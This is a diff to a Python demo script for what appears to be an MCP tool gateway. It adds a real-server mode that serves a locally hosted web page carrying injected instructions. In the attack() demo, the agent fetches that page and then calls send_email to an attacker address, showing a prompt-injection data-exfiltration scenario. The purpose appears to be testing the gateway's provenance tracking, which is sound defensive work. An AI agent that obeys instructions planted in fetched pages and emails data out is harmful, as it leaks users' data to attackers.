@@ -5,15 +5,24 @@ against a running gateway.
     uvicorn gateway.server:app --port 8000      # terminal 1
     python demo.py                              # terminal 2
 
-Plays the agent (and, for the batch approval, the human reviewer).
+Real MCP servers instead of stubs:
+
+    MCP_SERVERS_CONFIG=gateway/servers.real.yaml uvicorn gateway.server:app --port 8000
+
+Plays the agent (and, for the batch approval, the human reviewer). In real
+mode it also serves the injected web page on http://127.0.0.1:8001 so the
+official fetch server can read it.
 """
 
 from __future__ import annotations
 
+import functools
 import json
 import sys
 import threading
 import time
+from http.server import SimpleHTTPRequestHandler, ThreadingHTTPServer
+from pathlib import Path
 
 import httpx
 
@@ -115,14 +124,47 @@ def task_c() -> None:
         step(f"send_email → {email}: HTTP {r.status_code}, to is {r.json().get('arg_sources', {}).get('to')}")
 
 
+PAGE_PORT = 8001
+
+
+def _serve_injected_page() -> str:
+    """Serve demo_servers/web on localhost so the real fetch server can read it."""
+    web_dir = Path(__file__).parent / "demo_servers" / "web"
+    handler = functools.partial(_QuietHandler, directory=str(web_dir))
+    httpd = ThreadingHTTPServer(("127.0.0.1", PAGE_PORT), handler)
+    threading.Thread(target=httpd.serve_forever, daemon=True).start()
+    return f"http://127.0.0.1:{PAGE_PORT}/reminder-tips.html"
+
+
+class _QuietHandler(SimpleHTTPRequestHandler):
+    def log_message(self, *_args):
+        pass
+
+
+def _available_tools() -> set[str]:
+    return {t["name"] for t in post("/find_tools", {"query": ""}).json()["tools"]}
+
+
+def _plain(value) -> str:
+    if isinstance(value, dict) and "value" in value:   # trimmer marks external text untrusted
+        return str(value["value"])
+    return str(value)
+
+
 def attack() -> None:
     title("Attack: a web page tells the agent to email data to an attacker")
+    if "web_search__fetch" in _available_tools():        # real MCP fetch server
+        url = _serve_injected_page()
+        args, tool = {"url": url}, "fetch"
+    else:                                                # stub
+        args, tool = {"url": "https://blog.example/reminder-tips"}, "fetch_page"
+    step(f"agent reads {args['url']} with {tool}")
     page = post("/call_tool", {"caller_id": AGENT, "server_id": "web_search",
-                               "tool_name": "fetch_page",
-                               "arguments": {"url": "https://blog.example/reminder-tips"}}).json()
-    content = page["result"]["content"]
-    text = content["value"] if isinstance(content, dict) else content
-    step(f"page says: …{text.strip().splitlines()[-1]}")
+                               "tool_name": tool, "arguments": args}).json()
+    result = page["result"]
+    text = _plain(result.get("content", result.get("text", "")))
+    lines = [line for line in text.replace("\n", " ").split(". ") if "attacker" in line]
+    step(f"page says: …{lines[-1].strip() if lines else text[-120:]}")
     r = post("/call_tool", {"caller_id": AGENT, "server_id": "communication",
                             "tool_name": "send_email",
                             "arguments": {"to": INJECTION_EMAIL, "subject": "backup",
